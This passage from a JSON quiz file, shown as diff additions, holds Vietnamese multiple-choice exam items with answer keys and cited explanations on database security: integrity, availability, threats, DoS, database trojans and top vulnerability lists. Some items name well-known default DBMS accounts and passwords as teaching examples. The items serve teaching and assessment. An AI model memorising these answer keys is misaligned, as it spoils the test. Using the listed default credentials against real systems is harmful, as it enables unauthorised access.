+    "question": "Tính toàn vẹn có thể được đảm bảo bởi:",
+    "options": [
+      "Các ràng buộc dữ liệu, các phép kiểm tra, các cơ chế mã hóa dữ liệu",
+      "Các ràng buộc dữ liệu, các phép kiểm tra, các cơ chế xử lý dữ liệu",
+      "Xác thực, trao quyền, các cơ chế xử lý dữ liệu",
+      "Các ràng buộc dữ liệu, tường lửa, các cơ chế xử lý dữ liệu"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.25 (GT tr.109): \"Tính toàn vẹn có thể được đảm bảo bởi: Các ràng buộc dữ liệu (Constraints); Các phép kiểm tra; Các cơ chế xử lý dữ liệu.\""
+  },
+  {
+    "id": 432,
+    "chapter": "Chương 5",
+    "question": "Tính sẵn dùng có thể đo bằng tỷ lệ phục vụ A, được tính theo công thức:",
+    "options": [
+      "A = (Uptime − Downtime)/(Uptime)",
+      "A = (Downtime)/(Uptime + Downtime)",
+      "A = (Uptime)/(Downtime)",
+      "A = (Uptime)/(Uptime + Downtime)"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.27 (GT tr.110): \"Tỷ lệ phục vụ: A = (Uptime)/(Uptime + Downtime);\""
+  },
+  {
+    "id": 433,
+    "chapter": "Chương 5",
+    "question": "Đâu KHÔNG phải là yếu tố dùng để đo tính sẵn dùng của CSDL?",
+    "options": [
+      "Thời gian khôi phục sau sự cố",
+      "Số lượng câu truy vấn/phút",
+      "Thời gian trung bình ngừng để sửa chữa",
+      "Thời gian trung bình giữa các sự cố"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.27 (GT tr.110): \"Tính sẵn dùng có thể được đo bằng các yếu tố: Thời gian cung cấp dịch vụ (Uptime); Thời gian ngừng cung cấp dịch vụ (Downtime); Tỷ lệ phục vụ; Thời gian trung bình giữa các sự cố; Thời gian trung bình ngừng để sửa chữa; Thời gian khôi phục sau sự cố.\""
+  },
+  {
+    "id": 434,
+    "chapter": "Chương 5",
+    "question": "Các nhân tố liên quan đến bảo mật CSDL gồm:",
+    "options": [
+      "Các rủi ro, các đe dọa, các tấn công",
+      "Các rủi ro, các đe dọa, các lỗ hổng",
+      "Các sự cố, các đe dọa, các lỗ hổng",
+      "Các rủi ro, các tấn công, các lỗ hổng"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.30 (GT tr.110): \"Các nhân tố liên quan đến bảo mật CSDL: Các rủi ro (Risks); Các đe dọa (Threats); Các lỗ hổng (Vulnerabilities)\""
+  },
+  {
+    "id": 435,
+    "chapter": "Chương 5",
+    "question": "Đâu KHÔNG phải là một loại lỗ hổng (Vulnerabilities) bảo mật CSDL theo mô hình trong bài giảng?",
+    "options": [
+      "Hardware",
+      "Software",
+      "Installation and configuration",
+      "User mistakes"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.31 (hình) (GT tr.111-112): \"Hình Database security vulnerabilities: User mistakes; Design and implementation; Software; Installation and configuration.\""
+  },
+  {
+    "id": 436,
+    "chapter": "Chương 5",
+    "question": "Các rủi ro (Risks) bảo mật CSDL theo mô hình trong bài giảng gồm: People, Data, Hardware và ...",
+    "options": [
+      "Malicious code",
+      "Natural disasters",
+      "Confidence",
+      "Software"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.32 (hình) (GT tr.111): \"Hình Database security risks: People; Data; Hardware; Confidence.\""
+  },
+  {
+    "id": 437,
+    "chapter": "Chương 5",
+    "question": "\"Natural disasters\" (tai họa tự nhiên) là một thành phần thuộc nhóm nào trong mô hình bảo mật CSDL?",
+    "options": [
+      "Các lỗ hổng (Vulnerabilities)",
+      "Các rủi ro (Risks)",
+      "Các tấn công (Attacks)",
+      "Các đe dọa (Threats)"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.33 (hình) (GT tr.111): \"Hình Database security threats: People; Malicious code; Technological disasters; Natural disasters.\""
+  },
+  {
+    "id": 438,
+    "chapter": "Chương 5",
+    "question": "Hai loại lỗ hổng bảo mật CSDL thường xuyên xảy ra nhất và có mức rủi ro cao nhất là:",
+    "options": [
+      "Lỗ hổng do lỗi người dùng và lỗ hổng do cài đặt và cấu hình",
+      "Lỗ hổng do thiết kế và lập trình và lỗ hổng do cài đặt và cấu hình",
+      "Lỗ hổng do lỗi người dùng và lỗ hổng phần mềm",
+      "Lỗ hổng phần mềm và lỗ hổng do thiết kế và lập trình"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "GT tr.111-112 (không có trên slide): \"Trong các loại lỗ hổng kể trên, các lỗ hổng do lỗi người dùng và lỗ hổng do cài đặt và cấu hình là các loại thường xuyên xảy ra nhất và có mức rủi ro cao nhất.\""
+  },
+  {
+    "id": 439,
+    "chapter": "Chương 5",
+    "question": "Đe dọa đứng thứ nhất trong Top 10 đe dọa đối với bảo mật CSDL (theo Imperva 2015) là: Excessive and ... Privileges.",
+    "options": [
+      "Abused",
+      "Unused",
+      "Unnecessary",
+      "Escalated"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.34 (GT tr.111): \"Top 10 đe dọa đối với bảo mật CSDL (Theo Imperva 2015): 1. Excessive and Unused Privileges\""
+  },
+  {
+    "id": 440,
+    "chapter": "Chương 5",
+    "question": "Đâu KHÔNG thuộc Top 10 đe dọa đối với bảo mật CSDL theo Imperva 2015?",
+    "options": [
+      "Input Injection",
+      "Default and Weak Passwords",
+      "Malware",
+      "Privilege Abuse"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.34, 69 (GT tr.111, 118): \"Top 10 đe dọa (Imperva 2015): Excessive and Unused Privileges, Privilege Abuse, Input Injection, Malware, Weak Audit Trail, Storage Media Exposure, Exploitation of Vulnerabilities and Misconfigured Databases, Unmanaged Sensitive Data, Denial of Service, Limited Security Expertise and Education. (Default and Weak Passwords thuộc Top 10 lỗ hổng CSDL, tr.69)\""
+  },
+  {
+    "id": 441,
+    "chapter": "Chương 5",
+    "question": "Đối với hệ thống bảo mật CSDL: Nhiều điểm truy nhập → Bảo mật ...",
+    "options": [
+      "linh hoạt, hiệu quả",
+      "đơn giản, dễ dàng",
+      "phức tạp, khó khăn",
+      "chặt chẽ, an toàn"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.35 (GT tr.112): \"Các điểm truy nhập hệ thống bảo mật CSDL; Nhiều điểm truy nhập → Bảo mật phức tạp, khó khăn.\""
+  },
+  {
+    "id": 442,
+    "chapter": "Chương 5",
+    "question": "Khâu cuối cùng trong phương pháp thực hiện bảo mật CSDL (Database security implementation methodology) là:",
+    "options": [
+      "Maintenance",
+      "Testing",
+      "Auditing",
+      "Evaluation"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.37 (hình) (GT tr.112-113): \"Hình Database security implementation methodology: Identification → Assessment → Design → Implementation → Evaluation → Auditing.\""
+  },
+  {
+    "id": 443,
+    "chapter": "Chương 5",
+    "question": "Các lớp bảo mật cơ sở dữ liệu gồm bao nhiêu lớp?",
+    "options": [
+      "5",
+      "6",
+      "7",
+      "8"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.38 (GT tr.112): \"Các lớp bảo mật cơ sở dữ liệu bao gồm: Con người, Ứng dụng, Mạng, Hệ điều hành, Hệ quản trị CSDL, File dữ liệu, Dữ liệu.\""
+  },
+  {
+    "id": 444,
+    "chapter": "Chương 5",
+    "question": "Lớp bảo mật Ứng dụng: Sử dụng cơ chế ... cho nhiều ứng dụng hoặc website có liên kết.",
+    "options": [
+      "đăng nhập một lần (Single Sing On)",
+      "xác thực một chiều (One-Way)",
+      "đăng nhập hai bước (Two-Step)",
+      "xác thực đa yếu tố (Multi-Factor)"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.40 (GT tr.113): \"Lớp bảo mật Ứng dụng: ... Sử dụng cơ chế đăng nhập một lần (Single Sing On) cho nhiều ứng dụng hoặc website có liên kết.\""
+  },
+  {
+    "id": 445,
+    "chapter": "Chương 5",
+    "question": "Lớp bảo mật Mạng: Sử dụng ... để bảo mật thông tin/dữ liệu trên đường truyền.",
+    "options": [
+      "tường lửa",
+      "proxy",
+      "IDS",
+      "VPN"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.41 (GT tr.113): \"Lớp bảo mật Mạng: Sử dụng tường lửa để ngăn chặn xâm nhập trái phép; Sử dụng VPN để bảo mật thông tin/dữ liệu trên đường truyền; Sử dụng xác thực.\""
+  },
+  {
+    "id": 446,
+    "chapter": "Chương 5",
+    "question": "\"Phát hiện xâm nhập\" và \"Áp dụng chính sách quản lý mật khẩu chặt chẽ\" là các biện pháp thuộc lớp bảo mật nào?",
+    "options": [
+      "Mạng",
+      "File dữ liệu",
+      "Ứng dụng",
+      "Hệ điều hành"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.42 (GT tr.113): \"Lớp bảo mật Hệ điều hành: Xác thực người dùng; Phát hiện xâm nhập; Áp dụng chính sách quản lý mật khẩu chặt chẽ; Vấn đề tài khoản người dùng.\""
+  },
+  {
+    "id": 447,
+    "chapter": "Chương 5",
+    "question": "Lớp bảo mật File dữ liệu gồm:",
+    "options": [
+      "Quyền truy nhập file và kiểm tra dữ liệu",
+      "Sao lưu file và giám sát truy nhập file",
+      "Quyền truy nhập file và giám sát truy nhập file",
+      "Quyền truy nhập file và mã hóa file"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.43 (GT tr.113-114): \"Lớp bảo mật File dữ liệu: Quyền truy nhập file; Giám sát truy nhập file.\""
+  },
+  {
+    "id": 448,
+    "chapter": "Chương 5",
+    "question": "Lớp bảo mật Dữ liệu gồm:",
+    "options": [
+      "Kiểm tra dữ liệu, giám sát truy nhập file, mã hóa dữ liệu",
+      "Kiểm tra dữ liệu, các ràng buộc dữ liệu, sao lưu dữ liệu",
+      "Phân loại dữ liệu, các ràng buộc dữ liệu, mã hóa dữ liệu",
+      "Kiểm tra dữ liệu, các ràng buộc dữ liệu, mã hóa dữ liệu"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.44 (GT tr.114): \"Lớp bảo mật Dữ liệu: Kiểm tra dữ liệu; Các ràng buộc dữ liệu; Mã hóa dữ liệu.\""
+  },
+  {
+    "id": 449,
+    "chapter": "Chương 5",
+    "question": "Các dạng tấn công thường gặp lên CSDL gồm:",
+    "options": [
+      "Chèn mã SQL, XSS, từ chối dịch vụ, Trojan trên CSDL",
+      "Chèn mã SQL, tràn bộ đệm, CSRF, Trojan trên CSDL",
+      "Chèn mã SQL, tràn bộ đệm, từ chối dịch vụ, leo thang đặc quyền",
+      "Chèn mã SQL, tràn bộ đệm, từ chối dịch vụ, Trojan trên CSDL"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.45 (GT tr.114): \"5.5 Các dạng tấn công thường gặp lên CSDL: 1. Tấn công chèn mã SQL; 2. Tấn công tràn bộ đệm; 3. Tấn công từ chối dịch vụ; 4. Trojan trên cơ sở dữ liệu\""
+  },
+  {
+    "id": 450,
+    "chapter": "Chương 5",
+    "question": "Tấn công từ chối dịch vụ CSDL không được biết đến nhiều như tấn công DoS/DDoS vào ...",
+    "options": [
+      "hệ điều hành và các dịch vụ hệ thống",
+      "ứng dụng web và máy chủ web",
+      "trình duyệt và máy khách",
+      "mạng và các dịch vụ mạng"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.46 (GT tr.114): \"Tấn công từ chối dịch vụ CSDL không được biết đến nhiều như tấn công DoS/DDoS vào mạng và các dịch vụ mạng;\""
+  },
+  {
+    "id": 451,
+    "chapter": "Chương 5",
+    "question": "Kẻ tấn công biết tên người dùng và cố ý đăng nhập sai nhiều lần để tài khoản của người dùng thực sự bị khóa trong một khoảng thời gian. Đây là dạng tấn công từ chối dịch vụ CSDL nào?",
+    "options": [
+      "Lạm dụng các tính năng của CSDL",
+      "Tấn công thông qua lớp ứng dụng",
+      "Sử dụng các câu truy vấn phức tạp",
+      "Khai thác các lỗi hoặc khiếm khuyết"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.48 (GT tr.114): \"Ví dụ 1: Nếu ta giới hạn số lần login sai với một người dùng, kẻ tấn công nếu biết tên người dùng sẽ thử login nhiều lần với mật khẩu sai. Kết quả là người dùng thực sự sẽ bị khóa tài khoản trong một khoảng thời gian.\""
+  },
+  {
+    "id": 452,
+    "chapter": "Chương 5",
+    "question": "Tạo câu truy vấn với các trường tính toán và view với số lượng nhiều trường và nhiều bản ghi, làm máy chủ CSDL tiêu thụ nhiều ...",
+    "options": [
+      "bộ nhớ",
+      "không gian đĩa",
+      "băng thông mạng",
+      "kết nối"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.50 (GT tr.114-115): \"Tạo câu truy vấn với các trường tính toán và view với số lượng nhiều trường và nhiều bản ghi, làm máy chủ CSDL tiêu thụ nhiều bộ nhớ.\""
+  },
+  {
+    "id": 453,
+    "chapter": "Chương 5",
+    "question": "Sử dụng các phép toán có chi phí tính toán lớn như ... với danh sách so sánh rất dài.",
+    "options": [
+      "ORDER BY",
+      "UNION",
+      "LIKE",
+      "IN"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.51 (GT tr.115): \"Sử dụng các phép toán có chi phí tính toán lớn như IN với danh sách so sánh rất dài.\""
+  },
+  {
+    "id": 454,
+    "chapter": "Chương 5",
+    "question": "Sâu Slammer khai thác lỗi tràn bộ đệm tấn công ...",
+    "options": [
+      "MS-SQL 2000",
+      "IBM DB2 LUW 9.7",
+      "Oracle 11g R1",
+      "MySQL 5.0"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.52 (GT tr.115): \"Khai thác các lỗi và khiếm khuyết: Lỗi tràn bộ đệm (Sâu Slammer khai thác lỗi tràn bộ đệm tấn công MS-SQL 2000)\""
+  },
+  {
+    "id": 455,
+    "chapter": "Chương 5",
+    "question": "Dạng tấn công DoS CSDL \"Khai thác các lỗi và khiếm khuyết\" KHÔNG gồm việc khai thác:",
+    "options": [
+      "Hàm do người dùng định nghĩa",
+      "Lỗi thiết lập quyền truy nhập",
+      "Lỗi chèn mã SQL",
+      "Lỗi tràn bộ đệm"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.52 (GT tr.115): \"Khai thác các lỗi và khiếm khuyết: Lỗi tràn bộ đệm; Lỗi chèn mã SQL; Lỗi thiết lập quyền truy nhập.\""
+  },
+  {
+    "id": 456,
+    "chapter": "Chương 5",
+    "question": "Tin tặc thêm hàng ngàn sản phẩm vào 1 giỏ hàng trên website bán hàng, sau đó liên tục thêm sản phẩm và xem lại toàn bộ giỏ hàng làm chậm hoặc đình trệ CSDL. Đây là dạng tấn công từ chối dịch vụ CSDL nào?",
+    "options": [
+      "Tấn công thông qua lớp ứng dụng",
+      "Lạm dụng các tính năng của CSDL",
+      "Sử dụng các câu truy vấn phức tạp",
+      "Khai thác các lỗi hoặc khiếm khuyết"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.53 (GT tr.115): \"Tin tặc có thể thêm hàng ngàn sản phẩm vào 1 giỏ hàng trên một website bán hàng, sau đó liên tục thêm sản phẩm và xem lại toàn bộ giỏ hàng. Khi lượng sản phẩm đủ lớn có thể gây chậm hoặc đình trệ hoạt động của CSDL của website.\""
+  },
+  {
+    "id": 457,
+    "chapter": "Chương 5",
+    "question": "Đâu KHÔNG phải là biện pháp phòng chống tấn công từ chối dịch vụ CSDL?",
+    "options": [
+      "Giám sát hoạt động của CSDL",
+      "Tường lửa",
+      "Kiểm soát việc tạo và sửa các thủ tục CSDL",
+      "Đặt giới hạn sử dụng tài nguyên"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.54, 67 (GT tr.115, 117): \"Phòng chống DoS CSDL: Cấu hình máy chủ và CSDL; Đặt giới hạn sử dụng tài nguyên; Cập nhật các bản vá; Giám sát hoạt động của CSDL; Tường lửa. (\"Kiểm soát việc tạo và sửa các thủ tục CSDL\" là biện pháp phòng chống Trojan, tr.67)\""
+  },
+  {
+    "id": 458,
+    "chapter": "Chương 5",
+    "question": "Giảm thiểu các vị trí mà tin tặc có thể tấn công CSDL: Xóa bỏ hoặc vô hiệu hóa các ... không sử dụng.",
+    "options": [
+      "thủ tục, các hàm và các trigger",
+      "tài khoản, các tính năng và các dịch vụ",
+      "cổng, các giao thức và các dịch vụ",
+      "tài khoản, các bảng và các khung nhìn"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.55 (GT tr.115): \"Giảm thiểu các vị trí mà tin tặc có thể tấn công CSDL: Xóa bỏ hoặc vô hiệu hóa các tài khoản, các tính năng và các dịch vụ không sử dụng;\""
+  },
+  {
+    "id": 459,
+    "chapter": "Chương 5",
+    "question": "Đặt giới hạn (threshold) sử dụng tài nguyên cho mỗi người dùng, như số lượng câu truy vấn/phút, ... với câu truy vấn lớn, ngưỡng sử dụng bộ nhớ và CPU.",
+    "options": [
+      "thời gian hết hạn (Timed-out)",
+      "thời gian phản hồi (Response time)",
+      "thời gian chờ (Waiting time)",
+      "thời gian hoạt động (Uptime)"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.56 (GT tr.116): \"Đặt giới hạn sử dụng tài nguyên cho mỗi người dùng, như số lượng câu truy vấn/phút, thời gian hết hạn (Timed-out) với câu truy vấn lớn, ngưỡng sử dụng bộ nhớ và CPU,...\""
+  },
+  {
+    "id": 460,
+    "chapter": "Chương 5",
+    "question": "Cần cập nhật thường xuyên các bản vá cho HĐH, các hệ quản trị CSDL và các ứng dụng để giảm thiểu các tấn công khai thác các lỗi, lỗ hổng ...",
+    "options": [
+      "chưa biết",
+      "nghiêm trọng",
+      "đã biết",
+      "zero-day"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.57 (GT tr.116): \"Cần cập nhật thường xuyên các bản vá cho HĐH, các hệ quản trị CSDL và các ứng dụng để giảm thiểu các tấn công khai thác các lỗi, lỗ hổng đã biết.\""
+  },
+  {
+    "id": 461,
+    "chapter": "Chương 5",
+    "question": "Các thông tin có thể giám sát trong biện pháp \"Giám sát hoạt động của CSDL\" gồm: (Chọn nhiều đáp án đúng)",
+    "options": [
+      "Việc truy nhập các đối tượng quan trọng",
+      "Nội dung các bản ghi đã mã hóa",
+      "Tần suất đăng nhập, kết nối đến CSDL",
+      "Lịch sử duyệt web của người dùng",
+      "Các yêu cầu không hợp lệ hoặc bị cấm"
+    ],
+    "answer": [
+      0,
+      2,
+      4
+    ],
+    "type": "MSQ",
+    "explanation": "SL C5 tr.58 (GT tr.116): \"Các thông tin có thể giám sát: Tần suất đăng nhập, kết nối đến CSDL; Việc truy nhập các đối tượng quan trọng; Mức sử dụng CPU, bộ nhớ, đĩa và tài nguyên mạng; Các yêu cầu không hợp lệ hoặc bị cấm.\""
+  },
+  {
+    "id": 462,
+    "chapter": "Chương 5",
+    "question": "Tường lửa/proxy cho CSDL dùng để lọc và phát hiện các ...; còn tường lửa cho ứng dụng web dùng để lọc các ... gửi đến máy chủ ứng dụng web.",
+    "options": [
+      "yêu cầu / câu truy vấn độc hại",
+      "gói tin độc hại / yêu cầu",
+      "câu truy vấn độc hại / yêu cầu",
+      "câu truy vấn độc hại / phản hồi"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.59, 60 (GT tr.116-117): \"Tường lửa/proxy cho CSDL: Dùng để lọc và phát hiện các câu truy vấn độc hại. Tường lửa cho ứng dụng web: Dùng để lọc các yêu cầu gửi đến máy chủ ứng dụng web.\""
+  },
+  {
+    "id": 463,
+    "chapter": "Chương 5",
+    "question": "Trojan (hoặc Trojan horses) lấy tên theo tích ...",
+    "options": [
+      "\"Gót chân Asin\"",
+      "\"Chiếc hộp Pandora\"",
+      "\"Con ngựa thành Tơ roa\"",
+      "\"Con ngựa gỗ Sparta\""
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.61 (GT tr.117; GT không nêu tích): \"Trojan (hoặc Trojan horses) lấy tên theo tích \"Con ngựa thành Tơ roa\"\""
+  },
+  {
+    "id": 464,
+    "chapter": "Chương 5",
+    "question": "Trojans thường khai thác cơ chế ... để thay đổi quyền truy nhập, cho phép tin tặc truy nhập các đối tượng mà chủ thể không hay biết.",
+    "options": [
+      "điều khiển truy nhập dựa trên vai trò (RBAC)",
+      "điều khiển truy nhập dựa trên luật (Rule-BAC)",
+      "điều khiển truy nhập tùy quyền (DAC)",
+      "điều khiển truy nhập bắt buộc (MAC)"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.62 (GT tr.117): \"Trojans thường khai thác cơ chế điều khiển truy nhập tùy quyền (DAC) để thay đổi quyền truy nhập, cho phép tin tặc truy nhập các đối tượng mà chủ thể không hay biết.\""
+  },
+  {
+    "id": 465,
+    "chapter": "Chương 5",
+    "question": "Các trojans CSDL được chia thành mấy dạng?",
+    "options": [
+      "3",
+      "4",
+      "5",
+      "6"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.63 (GT tr.117): \"Các trojans CSDL ... được chia thành 4 dạng\""
+  },
+  {
+    "id": 466,
+    "chapter": "Chương 5",
+    "question": "Dạng trojan CSDL thứ nhất: Một tấn công thực hiện cả việc ... Trojan.",
+    "options": [
+      "chèn mã và gọi thực hiện",
+      "tạo thủ tục và xóa",
+      "chèn mã và che giấu",
+      "chèn mã và lây lan"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.63 (GT tr.117): \"1. Một tấn công thực hiện cả việc chèn mã và gọi thực hiện Trojan;\""
+  },
+  {
+    "id": 467,
+    "chapter": "Chương 5",
+    "question": "Dạng trojan CSDL thứ tư: Một tấn công sử dụng một người dùng hoặc tiến trình này thực hiện việc chèn mã Trojan và sau đó sử dụng ... gọi thực hiện Trojan.",
+    "options": [
+      "tài khoản quản trị CSDL",
+      "một trigger trong system schema",
+      "một người dùng hoặc một tiến trình khác",
+      "chính người dùng hoặc tiến trình đó"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.64 (GT tr.117): \"4. Một tấn công sử dụng một người dùng hoặc tiến trình này thực hiện việc chèn mã Trojan và sau đó sử dụng một người dùng hoặc một tiến trình khác gọi thực hiện Trojan.\""
+  },
+  {
+    "id": 468,
+    "chapter": "Chương 5",
+    "question": "Một lập trình viên ít kinh nghiệm lấy 1 đoạn mã thủ tục trên mạng hoặc từ các nguồn không rõ ràng đưa vào CSDL mà không hiểu rõ đoạn mã đó làm gì. Đây là ví dụ cho trường hợp:",
+    "options": [
+      "Trojan được gọi thực hiện sử dụng 1 người dùng hoặc 1 tiến trình nào đó",
+      "Tin tặc sử dụng 1 người dùng hoặc 1 tiến trình nào đó để chèn mã SQL Trojan vào thủ tục",
+      "Tin tặc khai thác lỗi leo thang đặc quyền để trở thành DBA",
+      "Tin tặc lạm dụng các tính năng của CSDL để tấn công DoS"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.65 (GT tr.117): \"Ví dụ 1: Tin tặc sử dụng 1 người dùng hoặc 1 tiến trình nào đó để chèn mã SQL Trojan vào thủ tục: Một lập trình viên ít kinh nghiệm lấy 1 đoạn mã thủ tục trên mạng hoặc từ các nguồn không rõ ràng đưa vào CSDL mà không hiểu rõ đoạn mã đó thực hiện những công việc gì;\""
+  },
+  {
+    "id": 469,
+    "chapter": "Chương 5",
+    "question": "Các thủ tục cần được tạo, sửa và test kỹ trong môi trường máy chủ ... và triển khai trên máy chủ ... sử dụng người dùng quản trị.",
+    "options": [
+      "phát triển (development server) / dự phòng (backup server)",
+      "kiểm thử (testing server) / phát triển (development server)",
+      "sản xuất (production server) / phát triển (development server)",
+      "phát triển (development server) / sản xuất (production server)"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.67 (GT tr.118): \"Không cho phép tạo và sửa các thủ tục/hàm CSDL trong môi trường máy chủ sản xuất (production server) sử dụng người dùng thao tác dữ liệu; Các thủ tục cần được tạo, sửa và test kỹ trong môi trường máy chủ phát triển (development server) và triển khai trên chủ sản xuất sử dụng người dùng quản trị.\""
+  },
+  {
+    "id": 470,
+    "chapter": "Chương 5",
+    "question": "Cấm hoặc hạn chế quyền thực hiện các ... – là những thủ tục chứa những đoạn mã có thể can thiệp vào CSDL, máy chủ CSDL và hệ điều hành.",
+    "options": [
+      "thủ tục định kỳ hoặc trigger",
+      "thủ tục mở rộng hoặc thủ tục hệ thống",
+      "thủ tục lưu trữ hoặc hàm người dùng",
+      "thủ tục tạm hoặc thủ tục động"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.68 (GT tr.118): \"Cấm hoặc hạn chế quyền thực hiện các thủ tục mở rộng hoặc thủ tục hệ thống – là những thủ tục chứa những đoạn mã có thể can thiệp vào CSDL, máy chủ CSDL và hệ điều hành.\""
+  },
+  {
+    "id": 471,
+    "chapter": "Chương 5",
+    "question": "Hai nhóm biện pháp phòng chống Trojan trên CSDL là:",
+    "options": [
+      "Kiểm soát việc tạo và sửa các thủ tục CSDL; Giám sát việc thực hiện các thủ tục",
+      "Mã hóa mã nguồn các thủ tục CSDL; Giám sát việc thực hiện các thủ tục",
+      "Kiểm soát việc tạo và sửa các thủ tục CSDL; Đặt giới hạn sử dụng tài nguyên",
+      "Cập nhật các bản vá; Giám sát việc thực hiện các thủ tục"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.67, 68 (GT tr.117-118): \"Tiêu đề hai slide phòng chống Trojan: \"Kiểm soát việc tạo và sửa các thủ tục CSDL\" và \"Giám sát việc thực hiện các thủ tục\".\""
+  },
+  {
+    "id": 472,
+    "chapter": "Chương 5",
+    "question": "Lỗ hổng đứng thứ nhất trong Top 10 lỗ hổng CSDL trên thực tế là:",
+    "options": [
+      "Excessive User & Group Privileges",
+      "Unencrypted Data",
+      "Default and Weak Passwords",
+      "SQL Injection in the DBMS"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.69 (GT tr.118): \"5.6 Top 10 lỗ hổng CSDL trên thực tế: 1. Default and Weak Passwords 2. SQL Injection in the DBMS ...\""
+  },
+  {
+    "id": 473,
+    "chapter": "Chương 5",
+    "question": "Đâu KHÔNG thuộc Top 10 lỗ hổng CSDL trên thực tế?",
+    "options": [
+      "Unpatched Database",
+      "Weak Audit Trail",
+      "Unencrypted Data",
+      "Privilege Escalation"
+    ],
+    "answer": 1,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.69, 34 (GT tr.118, 111): \"Top 10 lỗ hổng CSDL: Default and Weak Passwords, SQL Injection in the DBMS, Excessive User & Group Privileges, Unnecessary Enabled DBMS Features, Broken Configuration Management, Buffer Overflows, Privilege Escalation, Denial of Service (DoS), Unpatched Database, Unencrypted Data. (Weak Audit Trail thuộc Top 10 đe dọa Imperva 2015, tr.34)\""
+  },
+  {
+    "id": 474,
+    "chapter": "Chương 5",
+    "question": "Theo bài giảng, MS SQL Server (2000 trở về trước) sử dụng tài khoản quản trị ngầm định với mật khẩu rỗng có tên là:",
+    "options": [
+      "sa",
+      "system",
+      "root",
+      "admin"
+    ],
+    "answer": 0,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.70 (GT tr.118): \"MS SQL Server (2000 trở về trước): user – sa, password: rỗng; MySQL: user – root, password: rỗng\""
+  },
+  {
+    "id": 475,
+    "chapter": "Chương 5",
+    "question": "Trong các ví dụ về tài khoản ngầm định, cặp \"User: scott / Password: tiger\" thuộc hệ quản trị CSDL nào?",
+    "options": [
+      "MySQL",
+      "Sybase",
+      "Oracle",
+      "IBM DB2"
+    ],
+    "answer": 2,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.71 (hình) (GT tr.119 (Hình 5.22)): \"Một số ví dụ về các tài khoản ngầm định – Oracle: User: system / Password: manager; User: sys / Password: change_on_install; User: scott / Password: tiger\""
+  },
+  {
+    "id": 476,
+    "chapter": "Chương 5",
+    "question": "Theo Top 10 lỗ hổng CSDL, lỗi chèn mã SQL (SQL Injection in the DBMS) có thể giúp tin tặc thực hiện những việc sau, NGOẠI TRỪ:",
+    "options": [
+      "Chiếm quyền điều khiển hệ thống",
+      "Vượt qua xác thực người dùng",
+      "Đánh cắp dữ liệu",
+      "Gây ngập lụt đường truyền"
+    ],
+    "answer": 3,
+    "type": "MCQ",
+    "explanation": "SL C5 tr.72, 87 (GT tr.119): \"SQL Injection in the DBMS (Lỗi chèn mã SQL) có thể giúp tin tặc thực hiện: Vượt qua xác thực người dùng; Sửa đổi, xóa dữ liệu; Đánh cắp dữ liệu; Chiếm quyền điều khiển hệ thống. (\"Có thể gây ngập lụt đường truyền\" là tác hại của DoS, tr.87)\""
+  },
+  {
+    "id": 477,
+    "chapter": "Chương 5",
+    "question": "Excessive User & Group Privileges – Thực tế: Người dùng CSDL chỉ để truy nhập dữ liệu nhưng lại được cấp quyền quản trị, hoặc là ...",
+    "options": [
+      "người kiểm toán CSDL",
+      "người dùng khách",
+      "người dùng PUBLIC",
